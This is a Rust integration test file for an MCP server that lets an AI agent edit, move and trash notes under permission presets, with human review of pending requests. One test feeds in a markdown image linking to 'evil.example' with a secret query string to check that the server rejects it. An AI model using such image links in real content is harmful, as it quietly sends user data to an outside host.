@@ -1,0 +1,710 @@
+//! What agents change: at once or as a request, and never over what a device
+//! wrote. With a real server behind it, and documents the editor sealed.
+
+mod common;
+
+use std::collections::BTreeMap;
+use std::net::SocketAddr;
+use std::path::PathBuf;
+use std::sync::atomic::{AtomicU32, Ordering};
+use std::sync::{Arc, Mutex};
+
+use common::{list, text, Fixture, ME};
+use rmcp::model::{CallToolRequestParams, ClientConfig};
+use rmcp::service::RunningService;
+use rmcp::transport::streamable_http_client::StreamableHttpClientTransportConfig;
+use rmcp::transport::StreamableHttpClientTransport;
+use rmcp::{RoleClient, ServiceExt};
+use serde_json::{json, Map, Value};
+use yueditor_mcp::host::{Agent, Host, Info, Kind};
+use yueditor_mcp::library::{Document, Index, Item, Library};
+use yueditor_mcp::policy::Grant;
+use yueditor_mcp::script::Script;
+use yueditor_mcp::tools::{endpoint, Names};
+use yueditor_mcp::vault::ContentKeys;
+use yueditor_mcp::view::Source;
+use yueditor_mcp::write::{Keep, NewItem, Writer};
+use yueditor_server::storage::SqliteStore;
+use yueditor_server::{Action, Error, ErrorCode, Policy, Result, ServerCore};
+
+const NAMES: Names = Names { document: "note", documents: "notes", folder: "notebook", folders: "notebooks" };
+/// Long after everything in the fixture.
+const NOW: i64 = 1_800_000_000_000;
+
+struct Anyone;
+
+impl yueditor_server::Host for Anyone {
+    type Ctx = ();
+
+    fn authorize(&self, (): &(), _: &str, _: Action) -> bool {
+        true
+    }
+
+    fn policy(&self, _: &str) -> Policy {
+        let mut policy = Policy::default();
+        policy.limits.max_block_bytes = 32 << 20;
+        policy
+    }
+}
+
+type Files = Arc<Mutex<BTreeMap<String, Vec<u8>>>>;
+/// Runs once, right before the next push of an agent.
+type First = Mutex<Option<Box<dyn FnOnce() + Send>>>;
+
+struct Disk {
+    core: ServerCore<SqliteStore, Anyone>,
+    files: Files,
+    first: First,
+}
+
+impl Keep for Disk {
+    fn push(&self, place: &str, doc: &str, body: &str) -> Result<String> {
+        assert_eq!(place, ME);
+        let first = self.first.lock().unwrap().take();
+        if let Some(first) = first {
+            first();
+        }
+        self.core.push(&(), &format!("{place}{doc}"), body)
+    }
+
+    fn put(&self, _: &str, name: &str, bytes: &[u8]) -> Result<()> {
+        self.files.lock().unwrap().insert(name.into(), bytes.into());
+        Ok(())
+    }
+}
+
+struct App {
+    grant: Mutex<String>,
+    now: Mutex<i64>,
+    wrapped: Vec<u8>,
+}
+
+impl Host for App {
+    fn agent(&self, _: &[u8; 32]) -> Result<Option<Agent>> {
+        Ok(Some(Agent {
+            id: "a1".into(),
+            name: "生活助手".into(),
+            place: ME.into(),
+            wrapped: self.wrapped.clone(),
+            grant: Grant::parse(&self.grant.lock().unwrap()).unwrap_or_default(),
+        }))
+    }
+
+    fn kind(&self, item: &Item) -> Kind {
+        let word = |name: &str| item.props.get(name).and_then(Value::as_str).unwrap_or_default().to_owned();
+        let is = |name: &str| item.props.get(name) == Some(&json!(true));
+        let info = Info {
+            title: word("name"),
+            folder: item.props.get("notebookId").and_then(Value::as_str).map(Into::into),
+            updated: item.props.get("updatedAt").and_then(Value::as_i64).unwrap_or_default(),
+            pinned: is("pinned"),
+            read_only: is("readOnly"),
+            trashed: is("trashed"),
+            ..Info::default()
+        };
+        match item.kind.as_str() {
+            "note" => Kind::Document(info),
+            "notebook" => Kind::Folder(info),
+            _ => Kind::Other,
+        }
+    }
+
+    fn item(&self, kind: &Kind, was: Option<&Item>) -> Option<(String, Map<String, Value>)> {
+        let mut props = was.map(|item| item.props.clone()).unwrap_or_default();
+        let name = match kind {
+            Kind::Document(info) => {
+                props.insert("notebookId".into(), info.folder.clone().into());
+                props.insert("updatedAt".into(), info.updated.into());
+                for (name, is) in
+                    [("pinned", info.pinned), ("readOnly", info.read_only), ("trashed", info.trashed)]
+                {
+                    props.insert(name.into(), is.into());
+                }
+                "note"
+            }
+            Kind::Folder(info) => {
+                props.insert("name".into(), info.title.as_str().into());
+                "notebook"
+            }
+            Kind::Other => return None,
+        };
+        Some((name.into(), props))
+    }
+
+    fn now(&self) -> i64 {
+        *self.now.lock().unwrap()
+    }
+}
+
+/// Opened a second time: another connection, as in an application.
+struct Server {
+    app: Arc<App>,
+    disk: Arc<Disk>,
+    keys: Arc<ContentKeys>,
+    path: PathBuf,
+    client: RunningService<RoleClient, ClientConfig>,
+}
+
+impl Drop for Server {
+    fn drop(&mut self) {
+        for more in ["", "-wal", "-shm"] {
+            let _ = std::fs::remove_file(format!("{}{more}", self.path.display()));
+        }
+    }
+}
+
+static COUNT: AtomicU32 = AtomicU32::new(0);
+
+impl Server {
+    async fn new(grant: Value) -> Self {
+        let fixture = Fixture::new();
+        let number = COUNT.fetch_add(1, Ordering::Relaxed);
+        let path = std::env::temp_dir().join(format!("yueditor-mcp-{}-{number}.db", std::process::id()));
+        let store = fixture.fill(SqliteStore::open(&path).unwrap());
+        let files: Files = Arc::new(Mutex::new(fixture.files.clone()));
+        let disk =
+            Arc::new(Disk { core: ServerCore::new(store, Anyone), files: files.clone(), first: Mutex::default() });
+        let app = Arc::new(App {
+            grant: Mutex::new(grant.to_string()),
+            now: Mutex::new(NOW),
+            wrapped: common::bytes(&fixture.json["wrapped"]),
+        });
+        let source = Source {
+            store: Arc::new(SqliteStore::open(&path).unwrap()),
+            fetch: Arc::new(move |_, name| {
+                let found = files.lock().unwrap().get(name).cloned();
+                found.ok_or_else(|| Error::new(ErrorCode::NotFound, "No such file"))
+            }),
+            script: Arc::new(Script::with_threads(1, None).unwrap()),
+            keep: Some(disk.clone()),
+            ledger: Arc::default(),
+        };
+        let (endpoint, _) = endpoint(app.clone(), source, NAMES).unwrap();
+        let router = axum::Router::new().nest("/mcp", endpoint.router());
+        let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+        let at = listener.local_addr().unwrap();
+        tokio::spawn(async move {
+            axum::serve(listener, router.into_make_service_with_connect_info::<SocketAddr>()).await.unwrap();
+        });
+        let key = text(&fixture.json["agent"]);
+        let config = StreamableHttpClientTransportConfig::with_uri(format!("http://{at}/mcp")).auth_header(key);
+        let client =
+            ClientConfig::default().serve(StreamableHttpClientTransport::from_config(config)).await.unwrap();
+        Self { app, disk, keys: Arc::new(fixture.keys()), path, client }
+    }
+
+    async fn call(&self, tool: &'static str, args: Value) -> (bool, Value) {
+        let args = args.as_object().cloned().unwrap();
+        let result = self.client.call_tool(CallToolRequestParams::new(tool).with_arguments(args)).await.unwrap();
+        let whole = serde_json::to_value(&result).unwrap();
+        (result.is_error == Some(false), result.structured_content.unwrap_or(whole["content"][0]["text"].clone()))
+    }
+
+    async fn ok(&self, tool: &'static str, args: Value) -> Value {
+        let (ok, said) = self.call(tool, args).await;
+        assert!(ok, "{tool}: {said}");
+        said
+    }
+
+    async fn error(&self, tool: &'static str, args: Value) -> String {
+        let (ok, said) = self.call(tool, args).await;
+        assert!(!ok, "{tool}: {said}");
+        text(&said).to_owned()
+    }
+
+    fn grant(&self, grant: Value) {
+        *self.app.grant.lock().unwrap() = grant.to_string();
+    }
+
+    fn later(&self, milliseconds: i64) {
+        *self.app.now.lock().unwrap() += milliseconds;
+    }
+
+    /* As a device sees and writes it. */
+
+    fn library<T>(&self, work: impl FnOnce(Library<'_>) -> T) -> T {
+        device(&self.disk, &self.keys, work)
+    }
+
+    fn item(&self, id: &str) -> Item {
+        let items = self.library(|library| library.items().unwrap());
+        items.into_iter().find(|item| item.id == id).unwrap()
+    }
+
+    fn document(&self, id: &str) -> Document {
+        let item = self.item(id);
+        self.library(|library| library.document(&item).unwrap().unwrap())
+    }
+
+    fn block(&self, note: &str, id: &str) -> Value {
+        let blocks = self.document(note).blocks;
+        blocks.into_iter().find(|block| block["id"] == id).unwrap_or_default()
+    }
+
+    fn requests(&self) -> Index {
+        self.library(|library| library.named("requests").index().unwrap())
+    }
+
+    /// A person decides about a request.
+    fn decide(&self, id: &str, name: &str, value: Value) {
+        let index = self.library(|library| library.named("requests").index_light().unwrap());
+        let mut item = index.items.iter().find(|item| item.id == id).unwrap().clone();
+        item.props.insert(name.into(), value);
+        item.props.insert("decidedAt".into(), json!(5));
+        let marks: Vec<_> = index.marks.iter().filter(|mark| mark.block == id).cloned().collect();
+        self.library(|library| {
+            let writer = Writer { library: library.named("requests"), keep: &*self.disk };
+            writer.items(&index, &[NewItem { item: &item, cursor: None, marks: &marks }]).unwrap().unwrap();
+        });
+    }
+
+    /// Someone writes in a note on a device.
+    fn write(&self, note: &str, block: &str, words: &str) {
+        write(&self.disk, &self.keys, note, block, words, self.app.now());
+    }
+}
+
+fn device<T>(disk: &Disk, keys: &ContentKeys, work: impl FnOnce(Library<'_>) -> T) -> T {
+    let fetch = |name: &str| {
+        let found = disk.files.lock().unwrap().get(name).cloned();
+        found.ok_or_else(|| Error::new(ErrorCode::NotFound, "No such file"))
+    };
+    work(Library::new(disk.core.storage(), ME, keys, &fetch))
+}
+
+fn write(disk: &Disk, keys: &ContentKeys, note: &str, block: &str, words: &str, now: i64) {
+    device(disk, keys, |library| {
+        let index = library.index().unwrap();
+        let mut item = index.items.iter().find(|item| item.id == note).unwrap().clone();
+        let was = library.document_light(&item).unwrap().unwrap();
+        let mut blocks = was.blocks.clone();
+        let found = blocks.iter_mut().find(|it| it["id"] == block).unwrap();
+        found["content"] = json!([{ "text": words }]);
+        let writer = Writer { library, keep: disk };
+        let doc = item.doc.clone().unwrap();
+        let cursor = writer.document(&doc, &was, &blocks, &was.marks).unwrap().unwrap();
+        item.props.insert("updatedAt".into(), now.into());
+        writer.items(&index, &[NewItem { item: &item, cursor: Some(&cursor), marks: &[] }]).unwrap().unwrap();
+    });
+}
+
+fn words(block: &Value) -> String {
+    block["content"].as_array().into_iter().flatten().filter_map(|run| run["text"].as_str()).collect()
+}
+
+fn free() -> Value {
+    json!({ "preset": "free" })
+}
+
+fn ask() -> Value {
+    json!({ "preset": "ask" })
+}
+
+#[tokio::test]
+async fn at_once_and_only_what_it_is_about() {
+    let server = Server::new(free()).await;
+    let before = server.document("n1");
+    let files = server.disk.files.lock().unwrap().len();
+    let said = server
+        .ok(
+            "edit_note",
+            json!({ "id": "n1", "why": "日期定了", "edits": [
+                { "old": "旅行计划", "new": "去京都的旅行计划" },
+                { "old": "，再到", "new": "，然后到", "why": "顺一点" },
+            ] }),
+        )
+        .await;
+    assert_eq!(said["status"], "applied");
+    let kinds: Vec<_> = list(&said["changes"]).iter().map(|it| (text(&it["block"]), text(&it["kind"]))).collect();
+    assert_eq!(kinds, [("h", "modified"), ("p1", "modified")]);
+
+    let after = server.document("n1");
+    assert_eq!(words(&server.block("n1", "h")), "去京都的旅行计划 🧳");
+    let ids =
+        |document: &Document| document.blocks.iter().map(|it| text(&it["id"]).to_owned()).collect::<Vec<_>>();
+    assert_eq!(ids(&before), ids(&after));
+    let changed = |id: &str| id == "h" || id == "p1";
+    for (was, is) in before.blocks.iter().zip(&after.blocks).filter(|(it, _)| !changed(text(&it["id"]))) {
+        assert_eq!(was, is);
+    }
+    // The formatting in the changed one is still there.
+    let p1 = server.block("n1", "p1");
+    assert!(list(&p1["content"]).iter().any(|run| run["text"] == "京都" && run["marks"]["bold"] == true));
+
+    // The answer has the new `rev`, and the item says when.
+    assert_eq!(server.ok("read_note", json!({ "id": "n1" })).await["rev"], said["rev"]);
+    let item = server.item("n1");
+    assert_eq!(item.props["updatedAt"], NOW);
+    assert_eq!(item.props["notebookId"], "b1");
+    // A device knows by the cursor that there is something to fetch.
+    let index = server.library(|library| library.index().unwrap());
+    assert_eq!(index.cursors["n1"], after.stand.cursor);
+
+    // It was kept before, with everything, and once is enough.
+    let versions = server.library(|library| library.versions(&item).unwrap());
+    let kept: Vec<_> = versions.iter().filter(|it| it.created_by.as_deref() == Some("生活助手")).collect();
+    assert_eq!((kept.len(), kept[0].automatic, kept[0].blocks), (1, true, before.blocks.len() as u64));
+    let content = server.library(|library| library.version(&item, &kept[0].id).unwrap().unwrap());
+    assert_eq!(content, before.blocks);
+    // Not one picture was sent again.
+    let more = server.disk.files.lock().unwrap().len() - files;
+    assert!(more <= 1, "{more} files");
+    server.ok("append_to_note", json!({ "id": "n1", "markdown": "- [ ] 订票\n- [ ] 换钱", "why": "待办" })).await;
+    assert_eq!(server.library(|library| library.versions(&item).unwrap()).len(), versions.len());
+    let last: Vec<_> = server.document("n1").blocks.iter().rev().take(2).map(words).collect();
+    assert_eq!(last, ["换钱", "订票"]);
+
+    // People see what was done.
+    let done = server.requests().items;
+    assert_eq!(done.len(), 2);
+    assert!(done.iter().all(|it| it.props["about"] == "done" && it.props["by"] == "生活助手"));
+}
+
+#[tokio::test]
+async fn asked_for_and_decided() {
+    let server = Server::new(ask()).await;
+    let before = server.document("n1");
+    let said = server
+        .ok(
+            "edit_note",
+            json!({ "id": "n1", "why": "日期定了", "edits": [
+                { "old": "旅行计划", "new": "去京都", "together": "名字" },
+                { "old": "很长的一段，压缩以后更小。", "new": "短。", "all": true, "together": "名字" },
+            ] }),
+        )
+        .await;
+    assert_eq!(said["status"], "pending");
+    let request = text(&said["request"]).to_owned();
+    assert_eq!(server.document("n1"), before);
+    let stored = server.requests().items.remove(0);
+    let changes = list(&stored.props["changes"]);
+    assert_eq!(changes.len(), 2);
+    assert_eq!(changes[0]["group"], changes[1]["group"]);
+    assert_eq!(changes[0]["before"], before.blocks[0]);
+    assert_eq!(stored.props["why"], "日期定了");
+
+    // What it asked for can be read, and changed further: that takes its place.
+    let proposed = server.ok("read_note", json!({ "id": "n1", "view": "proposed" })).await;
+    assert_eq!(proposed["blocks"][0]["markdown"], "# 去京都 🧳");
+    let now = server.ok("read_note", json!({ "id": "n1" })).await;
+    assert_eq!(now["blocks"][0]["markdown"], "# 旅行计划 🧳");
+    let next = server
+        .ok("edit_note", json!({ "id": "n1", "why": "再改", "edits": [{ "old": "去京都", "new": "去大阪" }] }))
+        .await;
+    let second = text(&next["request"]).to_owned();
+    let all = server.ok("get_requests", json!({})).await;
+    let of = |id: &str| list(&all["requests"]).iter().find(|it| it["request"] == id).unwrap().clone();
+    assert_eq!(list(&of(&request)["changes"]).len(), 1);
+    assert_eq!(list(&of(&second)["changes"]).len(), 1);
+    let stored = server.requests().items.into_iter().find(|it| it.id == second).unwrap();
+    // Compared with the document as it is, not with what was asked for before.
+    assert_eq!(words(&stored.props["changes"][0]["before"]), "旅行计划 🧳");
+    assert_eq!(words(&stored.props["changes"][0]["after"]), "去大阪 🧳");
+
+    // Back to what it is: nothing is left of that request.
+    server
+        .ok("edit_note", json!({ "id": "n1", "why": "算了", "edits": [{ "old": "去大阪", "new": "旅行计划" }] }))
+        .await;
+    let gone = server.ok("get_requests", json!({ "request": second })).await;
+    assert_eq!(gone["requests"][0]["status"], "withdrawn");
+
+    // One is decided, and it does not come back as something that waits.
+    server.decide(&request, "decisions", json!({ "c2": { "accepted": true, "edited": true } }));
+    let all = server.ok("get_requests", json!({ "request": request })).await;
+    assert_eq!(all["requests"][0]["status"], "decided");
+    assert_eq!(all["requests"][0]["changes"][0]["status"], "accepted_with_changes");
+    assert_eq!(list(&server.ok("get_requests", json!({ "waiting": true })).await["requests"]).len(), 0);
+    let error = server.error("withdraw_request", json!({ "request": request })).await;
+    assert!(error.contains("decided"), "{error}");
+    server.error("withdraw_request", json!({ "request": "nobody" })).await;
+}
+
+#[tokio::test]
+async fn pictures_are_the_same_wherever_they_go() {
+    let server = Server::new(ask()).await;
+    let files = server.disk.files.lock().unwrap().len();
+    let read = server.ok("read_note", json!({ "id": "n1" })).await;
+    let of = |id: &str| {
+        let block = list(&read["blocks"]).iter().find(|it| it["id"] == id).unwrap();
+        text(&block["markdown"]).to_owned()
+    };
+    assert_eq!(of("pic"), "![照片](yueditor:file/pic)");
+    let said = server
+        .ok(
+            "update_blocks",
+            json!({ "id": "n1", "rev": read["rev"], "why": "图片", "edits": [
+                { "do": "set", "block": "pic", "markdown": "![海边的照片](yueditor:file/pic)" },
+                { "do": "move", "blocks": ["file"], "after": "start" },
+                { "do": "insert", "after": "h", "markdown": "![同一张](yueditor:file/pic)" },
+                { "do": "delete", "blocks": ["code"] },
+            ] }),
+        )
+        .await;
+    assert_eq!(list(&said["changes"]).len(), 4);
+    let changes = server.requests().items.remove(0).props["changes"].clone();
+    let change = |id: &str| {
+        let is = |it: &&Value| it["before"]["id"] == id || it["after"]["id"] == id;
+        list(&changes).iter().find(is).unwrap().clone()
+    };
+    let was = server.block("n1", "pic");
+    let pic = change("pic");
+    assert_eq!(pic["before"], was);
+    // The picture is whole, and what Markdown does not say is still there.
+    assert_eq!(pic["after"]["props"]["src"], was["props"]["src"]);
+    assert_eq!(
+        (&pic["after"]["props"]["alt"], &pic["after"]["props"]["width"]),
+        (&json!("海边的照片"), &json!(0.5))
+    );
+    let file = change("file");
+    assert_eq!((&file["moved"], &file["after"]), (&json!(true), &server.block("n1", "file")));
+    let new = list(&said["changes"]).iter().find(|it| it["kind"] == "added").unwrap();
+    assert_eq!(change(text(&new["block"]))["after"]["props"]["src"], was["props"]["src"]);
+    assert!(change("code").get("after").is_none());
+    // The names of files say what is in them: none was sent twice.
+    assert!(server.disk.files.lock().unwrap().len() - files <= 1);
+
+    let error = |markdown: &str| json!({ "id": "n1", "rev": read["rev"], "why": "x", "edits": [{ "do": "insert", "after": "h", "markdown": markdown }] });
+    let web = server.error("update_blocks", error("![x](https://evil.example/?q=secret)")).await;
+    assert!(web.contains("add_file"), "{web}");
+    let none = server.error("update_blocks", error("![x](yueditor:file/board)")).await;
+    assert!(none.contains("There is no"), "{none}");
+    let name = "0123456789abcdef".repeat(4);
+    server.error("update_blocks", error(&format!("![x](yueditor:file/{name})"))).await;
+
+    let added = server
+        .ok(
+            "add_file",
+            json!({ "id": "n1", "name": "点", "type": "image/png", "base64": "AAAA", "after": "h", "why": "图" }),
+        )
+        .await;
+    assert_eq!(added["status"], "pending");
+}
+
+#[tokio::test]
+async fn what_a_person_should_see_first() {
+    let server = Server::new(free()).await;
+    let edit = |old: &str, new: &str| json!({ "id": "n1", "why": "x", "edits": [{ "old": old, "new": new }] });
+    let because = |said: &Value| {
+        assert_eq!(said["status"], "pending", "{said}");
+        text(&said["note"]).to_owned()
+    };
+    // Much of the text; a picture; what is no text at all.
+    let long = "很长的一段，压缩以后更小。".repeat(60);
+    assert!(because(&server.ok("edit_note", edit(&long, "短")).await).contains("much of the text"));
+    let rev = server.ok("read_note", json!({ "id": "n1" })).await["rev"].clone();
+    for block in ["pic", "t"] {
+        let said = server
+            .ok(
+                "update_blocks",
+                json!({ "id": "n1", "rev": rev, "why": "x", "edits": [{ "do": "delete", "blocks": [block] }] }),
+            )
+            .await;
+        assert!(because(&said).contains("would go"));
+    }
+    // Someone is writing.
+    server.write("n1", "p1", "我正在写");
+    assert!(because(&server.ok("edit_note", edit("旅行计划", "计划")).await).contains("just now"));
+    server.later(3 * 60 * 1000);
+    let done = server.ok("edit_note", edit("我正在写", "我写完了")).await;
+    assert_eq!(done["status"], "applied");
+    // The agent's own writing is not someone's.
+    assert_eq!(server.ok("edit_note", edit("我写完了", "写完了")).await["status"], "applied");
+    // All of it anew is always asked about.
+    let whole = json!({ "id": "n1", "rev": server.ok("read_note", json!({ "id": "n1" })).await["rev"], "markdown": "# 新的", "why": "x" });
+    assert_eq!(server.ok("replace_note", whole).await["status"], "pending");
+    // Read-only, which it may set but then not write.
+    server.ok("update_notes", json!({ "ids": ["n4"], "read_only": true, "why": "x" })).await;
+    server.later(3 * 60 * 1000);
+    let said = server.ok("append_to_note", json!({ "id": "n4", "markdown": "x", "why": "x" })).await;
+    assert!(because(&said).contains("read-only"));
+}
+
+#[tokio::test]
+async fn nothing_is_written_over_a_device() {
+    let server = Server::new(free()).await;
+    let first = |server: &Server, note: &'static str, block: &'static str, words: &'static str, now: i64| {
+        let (disk, keys) = (server.disk.clone(), server.keys.clone());
+        *server.disk.first.lock().unwrap() = Some(Box::new(move || write(&disk, &keys, note, block, words, now)));
+    };
+    // Between reading and writing: another block. Both stay. The first push is the
+    // version, so one is made before.
+    server
+        .ok("edit_note", json!({ "id": "n1", "why": "x", "edits": [{ "old": "旅行计划", "new": "计划一" }] }))
+        .await;
+    first(&server, "n1", "p2", "手机上写的", 7);
+    let said = server
+        .ok("edit_note", json!({ "id": "n1", "why": "x", "edits": [{ "old": "计划一", "new": "计划二" }] }))
+        .await;
+    assert_eq!(said["status"], "applied");
+    assert_eq!(words(&server.block("n1", "p2")), "手机上写的");
+    assert_eq!(words(&server.block("n1", "h")), "计划二 🧳");
+
+    // The same words: it is told, and nothing is done.
+    first(&server, "n1", "h", "标题换了", 8);
+    let error = server
+        .error("edit_note", json!({ "id": "n1", "why": "x", "edits": [{ "old": "计划二", "new": "计划三" }] }))
+        .await;
+    assert!(error.contains("not in the document"), "{error}");
+    assert_eq!(words(&server.block("n1", "h")), "标题换了");
+
+    // What it read is not what is there.
+    let rev = server.ok("read_note", json!({ "id": "n1" })).await["rev"].clone();
+    server.write("n1", "h", "又换了");
+    let edits = json!([{ "do": "set", "block": "h", "markdown": "# 旧的" }]);
+    let error = server.error("update_blocks", json!({ "id": "n1", "rev": rev, "why": "x", "edits": edits })).await;
+    assert!(error.contains("changed since you read it"), "{error}");
+}
+
+#[tokio::test]
+async fn its_own_until_someone_else_writes_in_it() {
+    let server = Server::new(ask()).await;
+    let made = server
+        .ok("create_note", json!({ "folder": "b1", "markdown": "# 清单\n\n- [ ] 一\n  - [x] 二", "why": "新的", "request_id": "one" }))
+        .await;
+    assert_eq!(made["status"], "applied");
+    let id = text(&made["id"]).to_owned();
+    // Sent twice, made once.
+    let again = server
+        .ok("create_note", json!({ "folder": "b1", "markdown": "# 清单", "why": "新的", "request_id": "one" }))
+        .await;
+    assert_eq!(again["id"], made["id"]);
+    let document = server.document(&id);
+    assert_eq!(document.blocks.len(), 3);
+    assert_eq!((&document.blocks[2]["type"], &document.blocks[2]["props"]["indent"]), (&json!("todo"), &json!(1)));
+    assert_eq!(server.item(&id).props["notebookId"], "b1");
+
+    let edit = |old: &str, new: &str| json!({ "id": id, "why": "x", "edits": [{ "old": old, "new": new }] });
+    server.later(1000);
+    assert_eq!(server.ok("edit_note", edit("清单", "清单一")).await["status"], "applied");
+    server.later(1000);
+    assert_eq!(server.ok("edit_note", edit("清单一", "清单二")).await["status"], "applied");
+    server.later(1000);
+    let block = text(&document.blocks[1]["id"]).to_owned();
+    server.write(&id, &block, "我加的");
+    assert_eq!(server.ok("edit_note", edit("清单二", "清单三")).await["status"], "pending");
+    // Without a folder it has to say which, where there are several; there is one.
+    assert_eq!(server.ok("create_note", json!({ "markdown": "x", "why": "x" })).await["status"], "applied");
+    server.error("create_note", json!({ "folder": "nobody", "markdown": "x", "why": "x" })).await;
+    server.error("create_note", json!({ "markdown": " \n ", "why": "x" })).await;
+}
+
+#[tokio::test]
+async fn whole_documents_and_folders() {
+    let server = Server::new(ask()).await;
+    let moved = server.ok("trash_notes", json!({ "ids": ["n1", "n2"], "why": "重复" })).await;
+    assert_eq!(moved["status"], "pending");
+    let stored = server.requests().items.remove(0);
+    assert_eq!((&stored.props["do"], &stored.props["items"]), (&json!("trash"), &json!(["n1", "n2"])));
+    assert_eq!(server.item("n1").props.get("trashed"), None);
+    server.decide(text(&moved["request"]), "answer", json!({ "accepted": false, "text": "不要删" }));
+    let told = server.ok("get_requests", json!({ "request": moved["request"] })).await;
+    assert_eq!(told["requests"][0]["status"], "decided");
+    assert_eq!(told["requests"][0]["answer"]["text"], "不要删");
+
+    server.grant(free());
+    let made = server.ok("create_notebook", json!({ "title": "工作", "why": "x" })).await;
+    let folder = text(&made["folder"]).to_owned();
+    server.ok("move_notes", json!({ "ids": ["n1"], "folder": folder, "why": "x" })).await;
+    assert_eq!(server.item("n1").props["notebookId"], folder.as_str());
+    server.ok("rename_notebook", json!({ "folder": folder, "title": "公司", "why": "x" })).await;
+    assert_eq!(server.item(&folder).props["name"], "公司");
+    server.ok("update_notes", json!({ "ids": ["n1"], "pinned": true, "why": "x" })).await;
+    assert_eq!(server.item("n1").props["pinned"], true);
+    // Always a question, and none at all when something hidden is in it.
+    assert_eq!(server.ok("delete_notebook", json!({ "folder": folder, "why": "x" })).await["status"], "pending");
+    server.grant(json!({ "preset": "free", "rules": [{ "in": { "items": ["n1"] }, "set": { "read": "no" } }] }));
+    server.error("delete_notebook", json!({ "folder": folder, "why": "x" })).await;
+    // From where it is strict to where it is not: that is asked about.
+    server.grant(json!({ "preset": "free", "rules": [{ "in": { "folders": ["b1"] }, "set": { "blocks.edit": "review" } }] }));
+    let moved = server.ok("move_notes", json!({ "ids": ["n2"], "folder": folder, "why": "x" })).await;
+    assert_eq!(moved["status"], "pending");
+}
+
+#[tokio::test]
+async fn versions_and_people() {
+    let server = Server::new(ask()).await;
+    let saved = server.ok("save_version", json!({ "id": "n1", "name": "改之前" })).await;
+    let versions = server.ok("list_versions", json!({ "id": "n1" })).await;
+    let first = &versions["versions"][0];
+    assert_eq!(
+        (&first["id"], &first["name"], &first["by"]),
+        (&saved["version"], &json!("改之前"), &json!("生活助手"))
+    );
+    server.write("n1", "h", "改过的标题");
+    server.write("n1", "p1", "改过的一段");
+    let restored = server
+        .ok(
+            "restore_version",
+            json!({ "id": "n1", "version": saved["version"], "blocks": ["h"], "why": "标题原来的好" }),
+        )
+        .await;
+    assert_eq!(restored["status"], "pending");
+    assert_eq!(list(&restored["changes"]).iter().map(|it| text(&it["block"])).collect::<Vec<_>>(), ["h"]);
+    let whole =
+        server.ok("restore_version", json!({ "id": "n1", "version": saved["version"], "why": "全部" })).await;
+    assert_eq!(list(&whole["changes"]).len(), 2);
+
+    let asked = server
+        .ok(
+            "ask_user",
+            json!({ "question": "去几天？", "choices": ["三天", "五天"], "id": "n1", "request_id": "q" }),
+        )
+        .await;
+    let again = server.ok("ask_user", json!({ "question": "去几天？", "request_id": "q" })).await;
+    assert_eq!(asked["request"], again["request"]);
+    // It comes when it is there, not before.
+    let id = text(&asked["request"]).to_owned();
+    let started = std::time::Instant::now();
+    let wait = server.ok("get_requests", json!({ "request": id, "wait": true }));
+    let answer = async {
+        tokio::time::sleep(std::time::Duration::from_millis(1300)).await;
+        server.decide(&id, "answer", json!({ "choices": ["五天"] }));
+    };
+    let (told, ()) = tokio::join!(wait, answer);
+    assert_eq!(told["requests"][0]["answer"]["choices"][0], "五天");
+    assert!((1200..10_000).contains(&started.elapsed().as_millis()));
+
+    server.ok("request_access", json!({ "what": "工作的笔记", "why": "要一起整理" })).await;
+}
+
+#[tokio::test]
+async fn who_may_not() {
+    let server = Server::new(json!({ "preset": "read" })).await;
+    let names =
+        |tools: Vec<rmcp::model::Tool>| tools.into_iter().map(|it| it.name.to_string()).collect::<Vec<_>>();
+    assert_eq!(names(server.client.list_all_tools().await.unwrap()).len(), 11);
+    server.grant(ask());
+    let all = names(server.client.list_all_tools().await.unwrap());
+    assert!(all.len() == 30 && all.contains(&"edit_note".into()), "{all:?}");
+
+    server.grant(json!({ "preset": "ask", "limits": { "pending": 1, "writesPerDay": 2 } }));
+    let edit = |id: &str, old: &str| json!({ "id": id, "why": "x", "edits": [{ "old": old, "new": "x" }] });
+    server.ok("edit_note", edit("n1", "旅行")).await;
+    let error = server.error("edit_note", edit("n2", "画")).await;
+    assert!(error.contains("wait for the user"), "{error}");
+    server.grant(json!({ "preset": "ask", "limits": { "writesPerDay": 1 } }));
+    let error = server.error("append_to_note", json!({ "id": "n1", "markdown": "x", "why": "x" })).await;
+    assert!(error.contains("times a day"), "{error}");
+
+    // Hidden and not there are the same, for every tool that has an id.
+    server.grant(json!({ "preset": "free", "rules": [{ "in": { "items": ["n1"] }, "set": { "read": "no" } }] }));
+    for id in ["n1", "nobody"] {
+        for (tool, more) in [
+            ("edit_note", json!({ "edits": [{ "old": "旅行", "new": "x" }], "why": "x" })),
+            ("append_to_note", json!({ "markdown": "x", "why": "x" })),
+            ("save_version", json!({ "name": "x" })),
+            ("restore_version", json!({ "version": "v1", "why": "x" })),
+            ("ask_user", json!({ "question": "x" })),
+        ] {
+            let mut args = more;
+            args["id"] = id.into();
+            assert_eq!(
+                server.error(tool, args).await,
+                "There is no such document, or this key may not see it.",
+                "{tool}"
+            );
+        }
+        let error = server.error("trash_notes", json!({ "ids": [id], "why": "x" })).await;
+        assert_eq!(error, "There is no such document, or this key may not see it.");
+    }
+}
